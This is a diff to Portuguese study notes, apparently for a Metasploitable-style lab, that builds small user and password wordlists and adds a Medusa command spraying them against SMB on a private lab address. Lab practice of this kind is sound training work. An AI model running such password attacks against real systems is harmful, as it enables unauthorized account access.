@@ -43,4 +43,7 @@ usar o comando no terminal **less enum4_output.txt** para arbrir o arquivo criad
 criando wordlist de usuarios
 utilizar o comando no console para criar wordlist de usuarios **echo -e "user\nmsfadmin\nservuce" > smb_users.txt**
 utilizar o comado no console para criar wordlist de senhas **echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt**
+utilizar o comando medusa no console para achar o login e senha de acesso 
+**medusa -h 192.168.56.102 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50**
+
 
